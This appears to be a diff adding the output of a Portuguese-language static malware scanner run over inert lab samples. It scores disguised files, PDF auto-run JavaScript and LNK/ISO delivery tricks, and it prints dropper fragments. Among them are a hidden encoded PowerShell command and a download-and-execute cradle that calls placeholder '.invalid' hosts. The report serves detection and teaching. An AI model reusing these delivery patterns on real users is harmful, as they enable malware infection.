@@ -1,0 +1,145 @@
+[SEM INDÍCIOS   0] samples/geradas/01_nota_fiscal.txt
+   Arquivo de texto | 66 bytes | entropia 4.642 | sha256 50ff5c89f93f0732…
+
+[SUSPEITO  53] samples/geradas/02_fatura.pdf.exe
+   Executável Windows (PE/MZ) | 108032 bytes | entropia 6.087 | sha256 81a618f21cb87db9…
+   +35  Dupla extensão: parece '.pdf', mas é '.exe' [T1036.007] → 02_fatura.pdf.exe
+   +8   Executável SEM assinatura digital [T1553.002]
+   +3   APIs de resolução dinâmica de APIs [T1027.007] → GetProcAddress, LoadLibraryW
+   +3   Nome original declarado é 't64.exe' (arquivo foi renomeado)
+   +2   APIs de execução de comandos [T1106] → CreateProcessW
+   +1   APIs de anti-debug [T1622] → IsDebuggerPresent
+   +1   APIs de checagem de tempo (anti-sandbox) [T1497.003] → GetTickCount
+
+[ALTO RISCO 100] samples/geradas/03_boleto.pdf
+   Documento PDF | 391 bytes | entropia 5.068 | sha256 163d7b113fbafa06…
+   +25  Regra YARA: PDF_Conteudo_Ativo [T1204.002] → PDF com JavaScript/Launch disparado na abertura [$js2@0xfc, $o1@0x36]
+   +20  Nomes de objetos PDF ofuscados com #hex (ex.: /J#61vaScript) [T1027]
+   +20  PDF contém JavaScript [T1059.007] → 1 ocorrência(s)
+   +15  Combinação JavaScript + OpenAction: código roda assim que o PDF abre [T1204.002]
+   +10  PDF contém código JS [T1059.007] → 1 ocorrência(s)
+   +10  PDF executa uma ação ao abrir (/OpenAction) [T1204.002] → 1 ocorrência(s)
+
+[ALTO RISCO 100] samples/geradas/04_pedido.zip
+   Arquivo ZIP | 659 bytes | entropia 7.385 | sha256 11745ca7b5d74d71…
+   +10  Contêiner entrega 1 arquivo(s) executável(is)/script(s) [T1204.002] → nota_fiscal_2026.js
+   +10  Poucos arquivos e um deles executável: padrão de entrega de malware [T1566.001]
+    └─ [ALTO RISCO 100] nota_fiscal_2026.js
+       Script/texto (.js) | 743 bytes | entropia 5.51 | sha256 50148c5db599e396…
+       +25  PowerShell com comando codificado (-enc) [T1059.001] → oleto.ps1", false);   sh.Run("powershell -nop -w hidden -ep bypass -enc VwByAGkAdABlAC0ASABvAHMAdAAgACcAQQBtAG8AcwB0AHIAYQ
+       +25  Regra YARA: PowerShell_EncodedCommand [T1027] → PowerShell com -EncodedCommand e janela oculta [$ps@0x16e, $enc@0x192, $hid@0x17e]
+       +25  Regra YARA: JS_VBS_Dropper_Pattern [T1059.007] → Script WSH que cria shell e grava/roda arquivos [$a1@0xdd, $a2@0xce, $b1@0x168]
+       +15  PowerShell com janela oculta [T1564.003] → e);   sh.Run("powershell -nop -w hidden -ep bypass -enc VwByAGkAdABlAC0ASABvAHMAdAAgAC
+       +15  Bypass da política de execução do PowerShell [T1059.001] → un("powershell -nop -w hidden -ep bypass -enc VwByAGkAdABlAC0ASABvAHMAdAAgACcAQQBtAG8AcwB0
+       +15  Objeto COM de execução de comandos [T1059.005] → var sh = new ActiveXObject("WScript.Shell");   var x = new ActiveXObject("MSXML2.XMLHTTP");
+       +10  3 camada(s) de ofuscação revertida(s) estaticamente [T1140] → PowerShell -EncodedCommand (Base64 + UTF-16LE), String.fromCharCode, Concatenação de strings desfeita
+       +8   Criação de objeto ActiveX/COM [T1059] → nota fiscal"):   var sh = new ActiveXObject("WScript.Shell");   var x = new ActiveXObject("MS
+       +5   Extensão '.js' é executada diretamente pelo Windows
+       ▸ desofuscado (PowerShell -EncodedCommand (Base64 + UTF-16LE)): "Write-Host 'Amostra inerte do laboratorio Desmonta'"
+       ▸ desofuscado (String.fromCharCode): 'powershell'
+       ▸ desofuscado (Concatenação de strings desfeita): '// AMOSTRA INERTE DO LABORATÓRIO DESMONTA — a única instrução real é o Echo no final.\n/*\n  Imitação didática de um dropper JavaScript (padrão visto em campanhas de "nota fiscal"):\n  var sh = new Activ'
+       IOC urls: http://cdn-notas.exemplo.invalid/boleto.ps1
+
+[SUSPEITO  35] samples/geradas/05_contrato.docx
+   Documento Word (OOXML) | 1919 bytes | entropia 7.253 | sha256 7d9e70db507affaf…
+   +35  Template remoto (template injection): baixa a macro ao abrir [T1221] → http://modelos.exemplo.invalid/contrato.dotm
+
+[ALTO RISCO  85] samples/geradas/06_foto_ferias.jpg
+   Arquivo de texto | 201 bytes | entropia 5.146 | sha256 168120ae6bdacb15…
+   +30  Regra YARA: PowerShell_Download_Cradle [T1059.001] → PowerShell que baixa e executa conteúdo da internet [$ps@0x18, $d1@0x82, $d4@0x73]
+   +20  Arquivo é texto/script, mas finge ser '.jpg' [T1036.008]
+   +20  Função de download (download cradle) [T1105] → alid/a.ps1' # IEX (New-Object Net.WebClient).DownloadString($u) Write-Host 'Amostra inerte do
+   +15  Invoke-Expression (executa texto como código) [T1059.001] → /img.exemplo.invalid/a.ps1' # IEX (New-Object Net.WebClient).DownloadString($u) Wri
+   IOC urls: http://img.exemplo.invalid/a.ps1
+
+[ALTO RISCO  65] samples/geradas/07_wallpaper.png
+   Imagem PNG | 108102 bytes | entropia 6.089 | sha256 fbfe828986a66dae…
+   +50  Executável cifrado com XOR de 1 byte (chave 0x5a) [T1027.013] → stub DOS cifrado no offset 0x94
+   +15  108032 bytes escondidos depois do fim do PNG [T1027.003] → início: 1700ca5a595a5a5a5e5a5a5aa5a55a5a | entropia 6.09
+    └─ [BAIXO  18] [xor-0x5a@0x46].bin
+       Executável Windows (PE/MZ) | 108032 bytes | entropia 6.087 | sha256 81a618f21cb87db9…
+       +8   Executável SEM assinatura digital [T1553.002]
+       +3   APIs de resolução dinâmica de APIs [T1027.007] → GetProcAddress, LoadLibraryW
+       +3   Nome original declarado é 't64.exe' (arquivo foi renomeado)
+       +2   APIs de execução de comandos [T1106] → CreateProcessW
+       +1   APIs de anti-debug [T1622] → IsDebuggerPresent
+       +1   APIs de checagem de tempo (anti-sandbox) [T1497.003] → GetTickCount
+
+[BAIXO  10] samples/geradas/08_dados.bin
+   Binário sem assinatura conhecida | 65536 bytes | entropia 7.997 | sha256 96d92acbaa9bb700…
+   +10  Binário sem formato conhecido e totalmente aleatório (payload cifrado?) [T1027]
+
+[ALTO RISCO 100] samples/geradas/09_entrega.zip
+   Arquivo ZIP | 877 bytes | entropia 7.372 | sha256 a1ad8195367ae8cc…
+   +5   Contêiner dentro de contêiner (camadas para driblar filtros) [T1027]
+    └─ [SEM INDÍCIOS   0] LEIA-ME.txt
+       Arquivo de texto | 24 bytes | entropia 3.486 | sha256 0873a69a51607114…
+    └─ [ALTO RISCO 100] pedido.zip
+       Arquivo ZIP | 659 bytes | entropia 7.385 | sha256 11745ca7b5d74d71…
+       +10  Contêiner entrega 1 arquivo(s) executável(is)/script(s) [T1204.002] → nota_fiscal_2026.js
+       +10  Poucos arquivos e um deles executável: padrão de entrega de malware [T1566.001]
+        └─ [ALTO RISCO 100] nota_fiscal_2026.js
+           Script/texto (.js) | 743 bytes | entropia 5.51 | sha256 50148c5db599e396…
+           +25  PowerShell com comando codificado (-enc) [T1059.001] → oleto.ps1", false);   sh.Run("powershell -nop -w hidden -ep bypass -enc VwByAGkAdABlAC0ASABvAHMAdAAgACcAQQBtAG8AcwB0AHIAYQ
+           +25  Regra YARA: PowerShell_EncodedCommand [T1027] → PowerShell com -EncodedCommand e janela oculta [$ps@0x16e, $enc@0x192, $hid@0x17e]
+           +25  Regra YARA: JS_VBS_Dropper_Pattern [T1059.007] → Script WSH que cria shell e grava/roda arquivos [$a1@0xdd, $a2@0xce, $b1@0x168]
+           +15  PowerShell com janela oculta [T1564.003] → e);   sh.Run("powershell -nop -w hidden -ep bypass -enc VwByAGkAdABlAC0ASABvAHMAdAAgAC
+           +15  Bypass da política de execução do PowerShell [T1059.001] → un("powershell -nop -w hidden -ep bypass -enc VwByAGkAdABlAC0ASABvAHMAdAAgACcAQQBtAG8AcwB0
+           +15  Objeto COM de execução de comandos [T1059.005] → var sh = new ActiveXObject("WScript.Shell");   var x = new ActiveXObject("MSXML2.XMLHTTP");
+           +10  3 camada(s) de ofuscação revertida(s) estaticamente [T1140] → PowerShell -EncodedCommand (Base64 + UTF-16LE), String.fromCharCode, Concatenação de strings desfeita
+           +8   Criação de objeto ActiveX/COM [T1059] → nota fiscal"):   var sh = new ActiveXObject("WScript.Shell");   var x = new ActiveXObject("MS
+           +5   Extensão '.js' é executada diretamente pelo Windows
+           ▸ desofuscado (PowerShell -EncodedCommand (Base64 + UTF-16LE)): "Write-Host 'Amostra inerte do laboratorio Desmonta'"
+           ▸ desofuscado (String.fromCharCode): 'powershell'
+           ▸ desofuscado (Concatenação de strings desfeita): '// AMOSTRA INERTE DO LABORATÓRIO DESMONTA — a única instrução real é o Echo no final.\n/*\n  Imitação didática de um dropper JavaScript (padrão visto em campanhas de "nota fiscal"):\n  var sh = new Activ'
+           IOC urls: http://cdn-notas.exemplo.invalid/boleto.ps1
+
+[ALTO RISCO  80] samples/geradas/10_config.txt
+   Arquivo de texto | 144121 bytes | entropia 5.102 | sha256 293f3237cec14eff…
+   +40  Executável codificado em Base64 (offset 0x4c, 108032 bytes) [T1027]
+   +30  Regra YARA: PE_Em_Base64 [T1027] → Cabeçalho MZ codificado em Base64 (TVqQ / TVpQ / TVoA) [$b1@0x4c]
+   +10  Linha com 144049 caracteres (código esmagado/ofuscado) [T1027]
+    └─ [BAIXO  18] [base64@0x4c].bin
+       Executável Windows (PE/MZ) | 108032 bytes | entropia 6.087 | sha256 81a618f21cb87db9…
+       +8   Executável SEM assinatura digital [T1553.002]
+       +3   APIs de resolução dinâmica de APIs [T1027.007] → GetProcAddress, LoadLibraryW
+       +3   Nome original declarado é 't64.exe' (arquivo foi renomeado)
+       +2   APIs de execução de comandos [T1106] → CreateProcessW
+       +1   APIs de anti-debug [T1622] → IsDebuggerPresent
+       +1   APIs de checagem de tempo (anti-sandbox) [T1497.003] → GetTickCount
+
+[ALTO RISCO  65] samples/geradas/11_eicar.com
+   Arquivo de texto | 68 bytes | entropia 4.872 | sha256 275a021bbfb6489e…
+   +60  Regra YARA: EICAR_Arquivo_Teste → Arquivo de teste padrão EICAR (não é malware, existe para testar antivírus) [$e@0x0]
+   +5   Extensão '.com' é executada diretamente pelo Windows
+
+[ALTO RISCO 100] samples/geradas/13_curriculo.pdf.lnk
+   Atalho do Windows (LNK) | 638 bytes | entropia 3.013 | sha256 d369acd62894b58e…
+   +35  Dupla extensão: parece '.pdf', mas é '.lnk' [T1036.007] → 13_curriculo.pdf.lnk
+   +30  Atalho aponta para interpretador/LOLBin em vez de um documento [T1204.002] → C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe |                                                             -w hidden -ep bypass -enc VwByAGkAdABlAC0ASABvAHMAdAAgACcAQQBtAG8AcwB0AHIAYQAgAG
+   +30  Regra YARA: LNK_Executa_Interpretador [T1204.002] → Atalho .lnk que chama PowerShell/cmd/mshta [$p1@0x82]
+   +15  Argumentos com muitos espaços (escondem o comando na janela de propriedades) [T1036]
+   +15  PowerShell com janela oculta [T1564.003] → -w hidden -ep bypass -enc VwByAGkAdABlAC0ASABvAHMAdAAgAC
+   +15  Bypass da política de execução do PowerShell [T1059.001] → -w hidden -ep bypass -enc VwByAGkAdABlAC0ASABvAHMAdAAgACcAQQBtAG8AcwB0
+   +5   Extensão '.lnk' é executada diretamente pelo Windows
+
+[ALTO RISCO 100] samples/geradas/14_documentos.iso
+   Imagem de disco ISO | 65536 bytes | entropia 0.348 | sha256 bb70f46ab8e38512…
+   +15  PowerShell com janela oculta [T1564.003] → -w hidden -ep bypass -enc VwByAGkAdABlAC0ASABvAHMAdAAgAC
+   +15  Bypass da política de execução do PowerShell [T1059.001] → -w hidden -ep bypass -enc VwByAGkAdABlAC0ASABvAHMAdAAgACcAQQBtAG8AcwB0
+   +15  Imagem ISO entregue como download: técnica clássica para driblar o Mark-of-the-Web (MOTW) [T1553.005]
+   +10  Contêiner entrega 1 arquivo(s) executável(is)/script(s) [T1204.002] → Curriculo.pdf.lnk
+   +10  Poucos arquivos e um deles executável: padrão de entrega de malware [T1566.001]
+    └─ [SEM INDÍCIOS   0] LEIA.txt
+       Arquivo de texto | 17 bytes | entropia 3.337 | sha256 a4b760b2ead279bc…
+    └─ [ALTO RISCO 100] Curriculo.pdf.lnk
+       Atalho do Windows (LNK) | 638 bytes | entropia 3.013 | sha256 d369acd62894b58e…
+       +35  Dupla extensão: parece '.pdf', mas é '.lnk' [T1036.007] → Curriculo.pdf.lnk
+       +30  Atalho aponta para interpretador/LOLBin em vez de um documento [T1204.002] → C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe |                                                             -w hidden -ep bypass -enc VwByAGkAdABlAC0ASABvAHMAdAAgACcAQQBtAG8AcwB0AHIAYQAgAG
+       +30  Regra YARA: LNK_Executa_Interpretador [T1204.002] → Atalho .lnk que chama PowerShell/cmd/mshta [$p1@0x82]
+       +15  Argumentos com muitos espaços (escondem o comando na janela de propriedades) [T1036]
+       +15  PowerShell com janela oculta [T1564.003] → -w hidden -ep bypass -enc VwByAGkAdABlAC0ASABvAHMAdAAgAC
+       +15  Bypass da política de execução do PowerShell [T1059.001] → -w hidden -ep bypass -enc VwByAGkAdABlAC0ASABvAHMAdAAgACcAQQBtAG8AcwB0
+       +5   Extensão '.lnk' é executada diretamente pelo Windows
+
+Resumo: 13 item(ns) de topo, 21 arquivo(s) analisado(s) no total — ALTO RISCO: 9, BAIXO: 1, SEM INDÍCIOS: 1, SUSPEITO: 2
